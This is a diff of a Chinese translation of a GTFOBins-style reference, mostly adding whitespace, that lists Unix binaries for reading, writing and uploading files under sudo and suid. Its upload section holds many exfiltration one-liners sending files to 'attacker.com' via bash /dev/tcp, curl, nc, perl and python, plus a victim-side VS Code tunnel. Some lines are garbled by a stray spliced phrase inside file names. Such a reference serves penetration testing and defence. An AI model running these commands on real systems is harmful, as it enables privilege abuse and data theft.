 ### `uuencode`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 uuencode /path/to/input-file /dev/stdout | uudecode
 ```
@@ -5155,6 +5646,7 @@ vi /path/to/input-file
 ### `vim`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 vim -c ':redir! >/path/to/output-file | echo "DATA" | redir END | q'
 ```
@@ -5162,6 +5654,7 @@ vim -c ':redir! >/path/to/output-file | echo "DATA" | redir END | q'
 ### `w3m`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 w3m -dump /path/to/input-file
 ```
@@ -5170,6 +5663,7 @@ w3m -dump /path/to/input-file
 
 > **注意**: 文本文件被转储到当前 TTY（既不是 `stdout` 也不是 `stderr`).
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 wall --nobanner /path/to/input-file
 ```
@@ -5178,6 +5672,7 @@ wall --nobanner /path/to/input-file
 
 > **注意**: The file content is parsed as a sequence of `\x00` separated paths. On error the file content appears in a message.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 wc --files0-from /path/to/input-file
 ```
@@ -5186,6 +5681,7 @@ wc --files0-from /path/to/input-file
 
 > **注意**: 要读取的文件被视为 URL 列表，每行一个， `wget`. 实际上会获取这些 URL。内容会以某种修改后的形式作为错误消息出现。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 wget -i /path/to/input-file
 ```
@@ -5194,6 +5690,7 @@ wget -i /path/to/input-file
 
 > **注意**: 文件在用于显示文本的交互式 TUI 对话框中显示，可以使用箭头滚动长内容。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 whiptail --textbox --scrolltext /path/to/input-file 0 0
 ```
@@ -5201,6 +5698,7 @@ whiptail --textbox --scrolltext /path/to/input-file 0 0
 ### `xargs`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 xargs -a /path/to/input-file -0
 ```
@@ -5211,6 +5709,7 @@ xargs -a /path/to/input-file -0
 
 > **注意**: 读取的文件内容被错误打印损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 xmodmap -v /path/to/input-file
 ```
@@ -5220,6 +5719,7 @@ xmodmap -v /path/to/input-file
 > 这需要一个正在运行的 X 服务器。
 
 > **注意**: 文件在图形窗口中显示。
+
 ```bash
 xmore /path/to/input-file
 ```
@@ -5229,6 +5729,7 @@ xmore /path/to/input-file
 > 这需要一个正在运行的 X 服务器。
 
 > **注意**: 文件在图形窗口中显示。
+
 ```bash
 xpad -f /path/to/input-file
 ```
@@ -5248,6 +5749,7 @@ xz -c /path/to/input-file | xz -d
 ### `yelp`
 
 > **注意**: 这会生成一个图形窗口，其中包含的文件内容会被自动换行以某种方式损坏。
+
 ```bash
 yelp man:/path/to/input-file
 ```
@@ -5276,6 +5778,7 @@ unzip -p /path/to/temp-file
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 zsh -c 'echo "$(</path/to/input-file)"'
 ```
@@ -5283,6 +5786,7 @@ zsh -c 'echo "$(</path/to/input-file)"'
 **方法 2:**
 
 > **注意**: This spawns a pager if run in a TTY.
+
 ```bash
 zsh -c '</path/to/input-file'
 ```
@@ -5291,6 +5795,7 @@ zsh -c '</path/to/input-file'
 
 > **注意**: 内容实际上被命令解析和损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 zsoelim /path/to/input-file
 ```
@@ -5304,7 +5809,7 @@ zsoelim /path/to/input-file
 共 **84** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `arj` | 1 | sudo, suid, unprivileged |
 | 2 | `ash` | 1 | sudo, suid, unprivileged |
 | 3 | `bash` | 2 | sudo, suid, unprivileged |
@@ -5393,6 +5898,7 @@ zsoelim /path/to/input-file
 ### `arj`
 
 > **注意**: The `.arj` 后缀将被添加到 `x`.
+
 ```bash
 echo DATA >output-file
 arj a x output-file
@@ -5404,7 +5910,9 @@ arj e x /path/to/output-dir/
 ```bash
 ash -c 'echo DATA >/path/to/output-file'
 ```
+
 **suid** variant:
+
 ```bash
 ash -p -c 'echo DATA >/path/to/output-file'
 ```
@@ -5416,7 +5924,9 @@ ash -p -c 'echo DATA >/path/to/output-file'
 ```bash
 bash -c 'echo DATA >/path/to/output-file'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'echo DATA >/path/to/output-file'
 ```
@@ -5425,6 +5935,7 @@ bash -p -c 'echo DATA >/path/to/output-file'
 
 > **注意**: This only works interactively from an existing `bash` session. It adds timestamps to the output 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 HISTIGNORE='history *'
 history -c
@@ -5449,16 +5960,21 @@ echo DATA | cp /dev/stdin /path/to/output-file
 ### `cpio`
 
 > **注意**: 整个目录结构被复制到 `.`, 数据写入 `./path/to/temp-file`.
+
 ```bash
 echo DATA >/path/to/temp-file
 echo /path/to/temp-file | cpio -udp .
 ```
+
 **sudo** variant:
+
 ```bash
 echo DATA >/path/to/temp-file
 echo /path/to/temp-file | cpio -R 0:0 -udp .
 ```
+
 **suid** variant:
+
 ```bash
 echo DATA >/path/to/temp-file
 echo /path/to/temp-file | cpio -R 0:0 -udp .
@@ -5469,7 +5985,9 @@ echo /path/to/temp-file | cpio -R 0:0 -udp .
 ```bash
 csh -c 'echo DATA >/path/to/output-file'
 ```
+
 **suid** variant:
+
 ```bash
 csh -c 'echo DATA >/path/to/output-file' -b
 ```
@@ -5477,6 +5995,7 @@ csh -c 'echo DATA >/path/to/output-file' -b
 ### `csplit`
 
 > **注意**: 将数据写入 `xx0output-file` 中。如果需要，可以使用 `-f` (指定不同的前缀（而不是 `xx`).
+
 ```bash
 echo DATA >/path/to/temp-file
 csplit -z -b '%doutput-file' /path/to/temp-file 1
@@ -5486,6 +6005,7 @@ csplit -z -b '%doutput-file' /path/to/temp-file 1
 
 > **注意**: 文件实际上被解析并作为 CSV 处理。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 echo DATA >/path/to/temp-file
 csvtool trim t /path/to/temp-file -o /path/to/output-file
@@ -5524,7 +6044,9 @@ make dmiwrite
 echo DATA >/path/to/temp-file
 ./dmiwrite /path/to/temp-file x.dmi
 ```
+
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 dmidecode --no-sysfs -d x.dmi --dump-bin /path/to/output-file
 ```
@@ -5534,6 +6056,7 @@ dmidecode --no-sysfs -d x.dmi --dump-bin /path/to/output-file
 > 这要求用户具有足够的权限来运行 `docker`, 例如在 `docker` 组中或是 `root`.
 
 > **注意**: 通过将文件复制到临时容器 (`$CONTAINER_ID`) ，然后再复制到主机上的目标位置来写入文件。
+
 ```bash
 echo DATA >/path/to/temp-file
 docker cp /path/to/temp-file $CONTAINER_ID:temp-file
@@ -5551,6 +6074,7 @@ dos2unix -f -n /path/to/input-file /path/to/output-file
 > Basically `dosbox` 允许挂载本地文件系统，以便可以使用 DOS 命令进行修改。请注意使用 DOS 文件名约定 ([8.3](https://en.wikipedia.org/wiki/8.3_filename)) ）。
 
 > **注意**: 注意 `echo` 使用 DOS 样式的行终止符 (`\r\n`), 终止字符串，如果这有问题且您的场景允许，您可以在 `dosbox`, 然后 use `copy` 进行实际写入。
+
 ```bash
 dosbox -c 'mount c /' -c "echo DATA >c:\path\to\output" -c exit
 ```
@@ -5558,6 +6082,7 @@ dosbox -c 'mount c /' -c "echo DATA >c:\path\to\output" -c exit
 ### `ed`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ed /path/to/output-file
 a
@@ -5578,6 +6103,7 @@ elvish -c 'print DATA >/path/to/output-file'
 > 所有功能都在 Emacs 终端界面中操作。
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 emacs /path/to/output-file
 DATA
@@ -5589,6 +6115,7 @@ C-x C-s
 **方法 1:**
 
 > **注意**: 如果权限允许，文件会被移动（而不是复制）到目标位置。
+
 ```bash
 exiftool -filename=/path/to/output-file /path/to/input-file
 ```
@@ -5597,6 +6124,7 @@ exiftool -filename=/path/to/output-file /path/to/input-file
 
 > **注意**: The output file must exists, either empty or be a supported image 文件转储密码哈希。 The content is written amidst other content.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 exiftool "-description<=/path/to/input-file --filename /path/to/output-file
 ```
@@ -5605,6 +6133,7 @@ exiftool "-description<=/path/to/input-file --filename /path/to/output-file
 
 > **注意**: The output file must exists, either empty or be a supported image 文件转储密码哈希。 The content is written amidst other content.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 exiftool "-description=DATA --filename /path/to/output-file
 ```
@@ -5613,6 +6142,7 @@ exiftool "-description=DATA --filename /path/to/output-file
 
 > **注意**: Writes the metadata tags of the input file in textual format to the output.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 exiftool -description -W /path/to/output-file --filename /path/to/input-file
 ```
@@ -5620,6 +6150,7 @@ exiftool -description -W /path/to/output-file --filename /path/to/input-file
 ### `find`
 
 > **注意**: `DATA` 是一个格式字符串，它支持一些转义序列。
+
 ```bash
 find / -fprintf /path/to/output-file DATA -quit
 ```
@@ -5633,6 +6164,7 @@ gawk 'BEGIN { print "DATA" > "/path/to/output-file" }'
 ### `gcc`
 
 > **注意**: 这实际上会删除文件。
+
 ```bash
 gcc -x c /dev/null -o /path/to/input-file
 ```
@@ -5651,6 +6183,7 @@ gdb -nx -ex 'dump value /path/to/output-file "DATA"' -ex quit
 echo DATA >/path/to/input-file
 git diff /dev/null /path/to/input-file >x.patch
 ```
+
 ```bash
 git apply --unsafe-paths --directory / x.patch
 ```
@@ -5665,6 +6198,7 @@ go run /path/to/temp-文件转储密码哈希。go
 ### `gtester`
 
 > **注意**: Data to be written appears in an XML attribute in the output file (`<testbinary path="DATA">`).
+
 ```bash
 gtester DATA -o /path/to/output-file
 ```
@@ -5672,6 +6206,7 @@ gtester DATA -o /path/to/output-file
 ### `hashcat`
 
 > **注意**: Append data to the end of the output file, creating if does not exist.
+
 ```bash
 echo -n DATA | tee /path/to/wordlist | md5sum | awk '{print $1}' >/path/to/hash
 hashcat -m 0 --quiet --potfile-disable -o /path/to/output-file --outfile-format=2 --outfile-autohex-disable /path/to/hash /path/to/wordlist
@@ -5689,6 +6224,7 @@ echo DATA | iconv -f 8859_1 -t 8859_1 -o /path/to/output-file
 
 > **注意**: The content is written along with a number of `iptables` rules.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 iptables -A INPUT -i lo -j ACCEPT -m comment --comment DATA
 iptables -S
@@ -5721,6 +6257,7 @@ jrunscript -e 'var fw=new java.io.FileWriter("/path/to/output-file");
 
 > **注意**: Writes only the valid Java code to 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 jshell
 String x = "DATA";
@@ -5736,6 +6273,7 @@ julia -e 'open(f->write(f, "DATA"), /path/to/output-file, "w")'
 ### `latex`
 
 > **注意**: 文件只能写入当前目录，且 `.tex` 扩展名是必需的。
+
 ```bash
 latex '\documentclass{article}\newwrite\tempfile\begin{document}\immediate\openout\tempfile=output-文件转储密码哈希。tex\immediate\write\tempfile{DATA}\immediate\closeout\tempfile\end{document}'
 ```
@@ -5752,6 +6290,7 @@ q
 
 > **注意**: The content is written in a log 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 logrotate -l /path/to/output-file DATA
 ```
@@ -5759,6 +6298,7 @@ logrotate -l /path/to/output-file DATA
 ### `ltrace`
 
 > **注意**: The data to be written appears amid the library function call log, quoted and with special characters escaped in octal notation. The string representation will be truncated, pick a value big enough 指定不同的前缀（而不是 `999`. More generally, any binary that executes whatever library function call passing arbitrary data can be used in place of `ltrace -F DATA`.
+
 ```bash
 ltrace -s 999 -o /path/to/input-file ltrace -F DATA
 ```
@@ -5781,6 +6321,7 @@ lwp-download file:///path/to/temp-file /path/to/output-file
 **方法 2:**
 
 > **注意**: This actually copies a file to a destination.
+
 ```bash
 lwp-download file:///path/to/input-file /path/to/output-file
 ```
@@ -5808,6 +6349,7 @@ mv /path/to/temp-file /path/to/output-file
 
 > **注意**: Partial content is leaked as error messages inside some XML tags.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 mypy /path/to/input-file --junit-xml /path/to/output-file
 ```
@@ -5823,6 +6365,7 @@ DATA
 ### `nmap`
 
 > **注意**: The payload appears inside the regular nmap output.
+
 ```bash
 nmap -oG=/path/to/output-file DATA
 ```
@@ -5838,6 +6381,7 @@ node -e 'require("fs").writeFileSync("/path/to/output-file", "DATA")'
 > The payloads are compatible with GUI mode.
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 octave-cli --eval 'fid = fopen("/path/to/output-file", "w"); fputs(fid, "DATA"); fclose(fid);'
 ```
@@ -5859,6 +6403,7 @@ openssl enc -in /path/to/input-file -out /path/to/output-file
 ### `pandoc`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 echo DATA | pandoc -t plain -o /path/to/output-file
 ```
@@ -5866,6 +6411,7 @@ echo DATA | pandoc -t plain -o /path/to/output-file
 ### `pdflatex`
 
 > **注意**: 文件只能写入当前目录，且 `.tex` 扩展名是必需的。
+
 ```bash
 pdflatex '\documentclass{article}\newwrite\tempfile\begin{document}\immediate\openout\tempfile=output-文件转储密码哈希。tex\immediate\write\tempfile{DATA}\immediate\closeout\tempfile\end{document}'
 ```
@@ -5902,6 +6448,7 @@ python -c 'open("/path/to/output-file","w+").write("DATA")'
 
 Keep in mind that it's actually the server to perform the file write.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 redis-cli -h 127.0.0.1
 config set dir /path/to/output-dir/
@@ -5914,6 +6461,7 @@ save
 
 > **注意**: 这会将时间戳添加到输出文件中。这依赖于外部 `echo` 命令。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 rlwrap -l /path/to/output-file echo DATA
 ```
@@ -5927,6 +6475,7 @@ ruby -e 'File.open("/path/to/output-file", "w+") { |f| f.write("DATA") }'
 ### `rustc`
 
 > **注意**: The comment appears in the compiled program.
+
 ```bash
 echo 'fn main() { println!("DATA"); }' >/path/to/temp-file
 rustc /path/to/temp-file -o /path/to/output-file
@@ -5936,6 +6485,7 @@ rustc /path/to/temp-file -o /path/to/output-file
 
 > **注意**: This command creates a number of documentation files in the target directory, and the data is written in multiple locations, e.g., `src/temp_file/temp-文件转储密码哈希。html`, amidst other content.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 echo '//! DATA' >/path/to/temp-file
 rustdoc /path/to/temp-file -o /path/to/output-dir/
@@ -5947,6 +6497,7 @@ rustdoc /path/to/temp-file -o /path/to/output-dir/
 
 > **注意**: 数据被追加到文件中， `\n` 被转换为 `\r\n`.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 screen -L -Logfile /path/to/output-file echo DATA
 ```
@@ -5955,6 +6506,7 @@ screen -L -Logfile /path/to/output-file echo DATA
 
 > **注意**: 数据被追加到文件中， `\n` 被转换为 `\r\n`.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 screen -L /path/to/output-file echo DATA
 ```
@@ -5963,6 +6515,7 @@ screen -L /path/to/output-file echo DATA
 
 > **注意**: 内容出现在日志打印中。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 script -q -c '# DATA' /path/to/output-file
 ```
@@ -5976,6 +6529,7 @@ sed -n '1s/.*/DATA/w /path/to/output-file' /etc/hosts
 ### `shred`
 
 > **注意**: This actually deletes the chosen 文件转储密码哈希。
+
 ```bash
 shred -u /path/to/output-file
 ```
@@ -5983,6 +6537,7 @@ shred -u /path/to/output-file
 ### `shuf`
 
 > **注意**: 写入的文件内容通过添加换行符而被损坏。
+
 ```bash
 shuf -e DATA -o /path/to/output-file
 ```
@@ -5990,6 +6545,7 @@ shuf -e DATA -o /path/to/output-file
 ### `socat`
 
 > **注意**: The `echo` 命令实际上被使用。
+
 ```bash
 socat -u 'exec:echo DATA' open:/path/to/output-file,creat
 ```
@@ -5997,6 +6553,7 @@ socat -u 'exec:echo DATA' open:/path/to/output-file,creat
 ### `sort`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 echo DATA | sort -m -o /path/to/output-file
 ```
@@ -6004,6 +6561,7 @@ echo DATA | sort -m -o /path/to/output-file
 ### `split`
 
 > **注意**: 这将输入文件复制到当前工作目录中名为 `prefixaasuffix`, just make sure to pick a value big enough, 指定不同的前缀（而不是 `999`.
+
 ```bash
 split -b 999 --additional-suffix suffix /path/to/input-file prefix
 ```
@@ -6011,6 +6569,7 @@ split -b 999 --additional-suffix suffix /path/to/input-file prefix
 ### `sqlite3`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 sqlite3 /dev/null -cmd '.output /path/to/output-file' 'select "DATA";'
 ```
@@ -6018,6 +6577,7 @@ sqlite3 /dev/null -cmd '.output /path/to/output-file' 'select "DATA";'
 ### `ssh-copy-id`
 
 > **注意**: The input file must have the `.pub` file extension.
+
 ```bash
 ssh-copy-id -f -i /path/to/input-文件转储密码哈希。pub -t /path/to/output-file user@host
 ```
@@ -6025,6 +6585,7 @@ ssh-copy-id -f -i /path/to/input-文件转储密码哈希。pub -t /path/to/outp
 ### `strace`
 
 > **注意**: The data to be written appears amid the syscall log, quoted and with special characters escaped in octal notation. The string representation will be truncated, pick a value big enough 指定不同的前缀（而不是 `999`. More generally, any binary that executes whatever syscall passing arbitrary data can be used in place of `strace - DATA`.
+
 ```bash
 strace -s 999 -o /path/to/output-file strace - DATA
 ```
@@ -6032,6 +6593,7 @@ strace -s 999 -o /path/to/output-file strace - DATA
 ### `tar`
 
 > **注意**: The archive can also be prepared offline 然后 uploaded to the target.
+
 ```bash
 echo DATA >/path/to/temp-file
 tar cf /path/to/temp-文件转储密码哈希。tar /path/to/temp-file
@@ -6047,6 +6609,7 @@ nc -u localhost 1 <<<DATA
 ```
 
 虽然 `user` 是数据包转储文件的所有者，但调用用户必须能够在设备上捕获流量。
+
 ```bash
 tcpdump -ln -i lo -w /path/to/output-file -c 1 -Z user
 ```
@@ -6056,7 +6619,9 @@ tcpdump -ln -i lo -w /path/to/output-file -c 1 -Z user
 ```bash
 tcsh -c 'echo DATA >/path/to/output-file'
 ```
+
 **suid** variant:
+
 ```bash
 tcsh -bc 'echo DATA >/path/to/output-file'
 ```
@@ -6064,6 +6629,7 @@ tcsh -bc 'echo DATA >/path/to/output-file'
 ### `tee`
 
 > **注意**: Use `-a` 将数据追加到现有文件。
+
 ```bash
 echo DATA | tee /path/to/output-file
 ```
@@ -6072,6 +6638,7 @@ echo DATA | tee /path/to/output-file
 
 > **注意**: Content is leaked as error messages and written to 文件转储密码哈希。 The file extension must be one of the supported ones, e.g., `.ts`, `.tsx`, etc.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 tsc /path/to/input-文件转储密码哈希。ts --outFile /path/to/output-file
 ```
@@ -6079,6 +6646,7 @@ tsc /path/to/input-文件转储密码哈希。ts --outFile /path/to/output-file
 ### `update-alternatives`
 
 > **注意**: 在 `/path/to/output-file` 中写入指向 `/path/to/temp-file`.
+
 ```bash
 echo DATA >/path/to/temp-file
 update-alternatives --force --install /path/to/output-file x /path/to/temp-file 0
@@ -6093,7 +6661,9 @@ update-alternatives --force --install /path/to/output-file x /path/to/temp-file 
 ```
 curl -H 'xxx: DATA' http://localhost:6081/xxxxxxxxxx
 ```
+
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 varnishncsa -g request -q 'ReqURL ~ "/xxxxxxxxxx"' -F '%{yyy}i' -w /path/to/output-file
 ```
@@ -6101,6 +6671,7 @@ varnishncsa -g request -q 'ReqURL ~ "/xxxxxxxxxx"' -F '%{yyy}i' -w /path/to/outp
 ### `vi`
 
 > **注意**: Where `^[` 是 Esc 键。
+
 ```bash
 vi /path/to/output-file
 iDATA
@@ -6113,6 +6684,7 @@ w
 **方法 1:**
 
 > **注意**: This requires the user to be in the `libvirt` 组中。如果目标目录不存在，必须使用 `pool-create-as` 选项运行 `--build` 选项读取文件。 可以省略目标文件 ownership and permissions can be set in the XML.
+
 ```bash
 echo DATA >/path/to/temp-file
 
@@ -6146,6 +6718,7 @@ virsh -c qemu:///system pool-destroy x
 **方法 2:**
 
 > **注意**: This requires the user to be in the `libvirt` group.
+
 ```bash
 virsh -c qemu:///system pool-create-as x dir --target /path/to/dir/
 virsh -c qemu:///system vol-download --pool x input-file output-file
@@ -6155,6 +6728,7 @@ virsh -c qemu:///system pool-destroy x
 ### `wget`
 
 > **注意**: 要读取的文件被视为 URL 列表，每行一个， `wget`. 实际上会获取这些 URL。内容会以某种修改后的形式作为错误消息出现。
+
 ```bash
 wget -i /path/to/input-file -o /path/to/output-file
 ```
@@ -6170,6 +6744,7 @@ wget -i /path/to/input-file -o /path/to/output-file
 2. right-click on "Data" from the "Packet Details" pane, 并选择 "Export Packet Bytes...";
 
 3. 选择保存数据包转储的位置。
+
 ```bash
 wireshark -c 1 -i lo -k -f 'udp port 12345' &
 echo DATA | nc -u 127.127.127.127 12345
@@ -6196,7 +6771,7 @@ zsh -c 'echo DATA >/path/to/output-file'
 共 **34** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `ab` | 1 | sudo, suid, unprivileged |
 | 2 | `bash` | 2 | sudo, suid, unprivileged |
 | 3 | `busybox` | 1 | sudo, unprivileged |
@@ -6237,6 +6812,7 @@ zsh -c 'echo DATA >/path/to/output-file'
 ```bash
 ab -p /path/to/input-file http://attacker.com/
 ```
+
 **receiver**: `http-server`
 
 ### `bash`
@@ -6244,25 +6820,33 @@ ab -p /path/to/input-file http://attacker.com/
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 bash -c 'echo -e "POST / HTTP/0.9\n\n$(</path/to/input-file)" >/dev/tcp/attacker.com/12345'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'echo -e "POST / HTTP/0.9\n\n$(</path/to/input-file)" >/dev/tcp/attacker.com/12345'
 ```
+
 **receiver**: `http-server`
 
 **方法 2:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 bash -c 'echo -n "$(</path/to/input-file)" >/dev/tcp/attacker.com/12345'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'echo -n "$(</path/to/input-file)" >/dev/tcp/attacker.com/12345'
 ```
+
 **receiver**: `tcp-server`
 
 ### `busybox`
@@ -6270,15 +6854,18 @@ bash -p -c 'echo -n "$(</path/to/input-file)" >/dev/tcp/attacker.com/12345'
 > BusyBox 可能包含许多工具，运行 `busybox --list-full` 检查支持哪些其他二进制文件。
 
 > **注意**: 这通过 HTTP 服务器提供本地文件夹中的文件。
+
 ```bash
 busybox httpd -f -p 12345 -h .
 ```
+
 **receiver**: `http-client`
 
 ### `cancel`
 
 > **注意**: 数据作为 POST 请求与其他内容一起发送。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 cancel -h attacker.com:12345 -u DATA
 ```
@@ -6288,9 +6875,11 @@ cancel -h attacker.com:12345 -u DATA
 > **注意**: 这需要一个有效的 GitHub 账户。
 
 Run the command locally, 然后 on the attacker box navigate to <https://github.com/login/device>, ，使用提供的代码授权隧道。
+
 ```bash
 code tunnel --name xxxxxx
 ```
+
 **receiver** (导航到 <https://vscode.dev/tunnel/xxxxxx> where a remote VS Code instance can be used to download files from the victim box.
 
 从菜单中选择 "File" -> "Open Folder...", right-click on the explorer pane, 然后 select Download..." to download a 文件转储密码哈希。
@@ -6304,6 +6893,7 @@ Alternatively it's possible to just display files.):
 ```bash
 curl -X POST --data-binary @/path/to/input-file http://attacker.com
 ```
+
 **receiver**: `http-server`
 
 **方法 2:**
@@ -6311,23 +6901,29 @@ curl -X POST --data-binary @/path/to/input-file http://attacker.com
 ```bash
 curl -X POST --data-binary DATA http://attacker.com
 ```
+
 **receiver**: `http-server`
 
 **方法 3:**
 
 > **注意**: Data will be `\r\n` terminated.
+
 ```bash
 curl gopher://attacker.com:12345/_DATA
 ```
+
 **receiver**: `tcp-server`
 
 ### `finger`
 
 > **注意**: 命令挂起等待远程对等方关闭套接字。
+
 ```bash
 finger DATA@attacker.com
 ```
+
 **receiver** (攻击者机器上可以使用 TCP 服务器来接收数据。):
+
 ```bash
 nc -l -p 79 >/path/to/output-file
 ```
@@ -6335,19 +6931,24 @@ nc -l -p 79 >/path/to/output-file
 ### `ftp`
 
 > **注意**: Instead of `-a`, credentials can be supplied via the `user:password@host` connection string.
+
 ```bash
 ftp -a attacker.com
 put /path/to/input-file output-file
 ```
+
 **receiver**: `ftp-server`
 
 ### `hping3`
 
 > **注意**: 文件被连续发送为 ICMP 数据包（例如， `999` 字节），可选的 `--end` 参数在文件到达末尾时发出信号。
+
 ```bash
 hping3 attacker.com --icmp --data 999 --sign xxx --file /path/to/input-file
 ```
+
 **receiver** (攻击者机器上可以使用相同的程序来接收数据。):
+
 ```bash
 hping3 --icmp --listen xxx --dump
 ```
@@ -6357,7 +6958,9 @@ hping3 --icmp --listen xxx --dump
 ```bash
 kubectl proxy --address=0.0.0.0 --port=12345 --www=/path/to/dir/ --www-prefix=/x/
 ```
+
 **receiver** (攻击者机器上可以使用 HTTP 客户端来接收数据。):
+
 ```bash
 curl victim.com:12345/x/path/to/input-file -o /path/to/output-file
 ```
@@ -6369,10 +6972,13 @@ curl victim.com:12345/x/path/to/input-file -o /path/to/output-file
 1. `lpadmin -p printer -v socket://localhost -E` 创建一个虚拟打印机；
 2. `lpadmin -d printer` 将新打印机设置为默认打印机；
 3. `cupsctl --remote-any` 启用从互联网打印。
+
 ```bash
 lp /path/to/input-file -h attacker.com
 ```
+
 **receiver** (攻击者机器上可以使用 TCP 服务器来接收数据。):
+
 ```bash
 nc -l -p 9100 >/path/to/output-file
 ```
@@ -6380,6 +6986,7 @@ nc -l -p 9100 >/path/to/output-file
 ### `lua`
 
 > **注意**: This requires `lua-socket` 可用。
+
 ```bash
 lua -e '
   local f=io.open("/path/to/input-file", "rb")
@@ -6391,6 +6998,7 @@ lua -e '
   t:send(d);
   t:close();'
 ```
+
 **receiver**: `tcp-server`
 
 ### `nc`
@@ -6398,17 +7006,21 @@ lua -e '
 **方法 1:**
 
 > **注意**: 文件实际上由调用 Shell 读取。
+
 ```bash
 nc -l -p 12345 </path/to/input-file
 ```
+
 **receiver**: `tcp-client`
 
 **方法 2:**
 
 > **注意**: 文件实际上由调用 Shell 读取。
+
 ```bash
 nc attacker.com 12345 </path/to/input-file
 ```
+
 **receiver**: `tcp-server`
 
 ### `nginx`
@@ -6429,6 +7041,7 @@ EOF
 
 nginx -c /path/to/temp-file
 ```
+
 **receiver**: `http-client`
 
 ### `node`
@@ -6436,6 +7049,7 @@ nginx -c /path/to/temp-file
 ```bash
 node -e 'require("fs").createReadStream("/path/to/input-file").pipe(require("http").request("http://attacker.com/path/to/output-file"))'
 ```
+
 **receiver**: `http-server`
 
 ### `openssl`
@@ -6443,6 +7057,7 @@ node -e 'require("fs").createReadStream("/path/to/input-file").pipe(require("htt
 ```bash
 openssl s_client -quiet -connect attacker.com:12345 </path/to/input-file
 ```
+
 **receiver**: `tls-server`
 
 ### `perl`
@@ -6450,6 +7065,7 @@ openssl s_client -quiet -connect attacker.com:12345 </path/to/input-file
 ```bash
 perl -MIO::Socket::INET -e '$s = new IO::Socket::INET(PeerAddr=>"attacker.com", PeerPort=>80, Proto=>"tcp") or die;open(my $file, "<", "/path/to/input-file") or die;$content = join("", <$file>);close($file);$headers = "POST / HTTP/1.1\r\nHost: attacker.com\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: " . length($content) . "\r\nConnection: close\r\n\r\n";print $s $headers . $content;while (<$s>) { }close($s);'
 ```
+
 **receiver**: `http-server`
 
 ### `php`
@@ -6457,6 +7073,7 @@ perl -MIO::Socket::INET -e '$s = new IO::Socket::INET(PeerAddr=>"attacker.com", 
 ```bash
 php -S 0.0.0.0:80
 ```
+
 **receiver**: `http-client`
 
 ### `python`
@@ -6471,6 +7088,7 @@ if sys.version_info.major == 3: import urllib.request as r, urllib.parse as u
 else: import urllib as u, urllib2 as r
 r.urlopen("http://attacker.com", open("/path/to/input-file", "rb").read())'
 ```
+
 **receiver**: `http-server`
 
 **方法 2:**
@@ -6481,6 +7099,7 @@ if sys.version_info.major == 3: import http.server as s, socketserver as ss
 else: import SimpleHTTPServer as s, SocketServer as ss
 ss.TCPServer(("", 12345), s.SimpleHTTPRequestHandler).serve_forever()'
 ```
+
 **receiver**: `http-client`
 
 ### `restic`
@@ -6488,6 +7107,7 @@ ss.TCPServer(("", 12345), s.SimpleHTTPRequestHandler).serve_forever()'
 ```bash
 restic backup -r rest:http://attacker.com:12345/x /path/to/input-file
 ```
+
 **receiver** (The attacker must setup a server to receive the backups, in the following example [rest-server](https://github.com/restic/rest-server/) is used but there are other options. To start a new instance and create a new repository use:
 
 ```
@@ -6514,6 +7134,7 @@ rlogin -l DATA -p 12345 attacker.com
 ```bash
 ruby -run -e httpd . -p 80
 ```
+
 **receiver**: `http-client`
 
 ### `scp`
@@ -6521,6 +7142,7 @@ ruby -run -e httpd . -p 80
 ```bash
 scp /path/to/input-file user@attacker.com:/path/to/output-file
 ```
+
 **receiver**: `ssh-server`
 
 ### `sftp`
@@ -6529,6 +7151,7 @@ scp /path/to/input-file user@attacker.com:/path/to/output-file
 sftp user@attacker.com
 put /path/to/input-file /path/to/output-file
 ```
+
 **receiver**: `ssh-server`
 
 ### `smbclient`
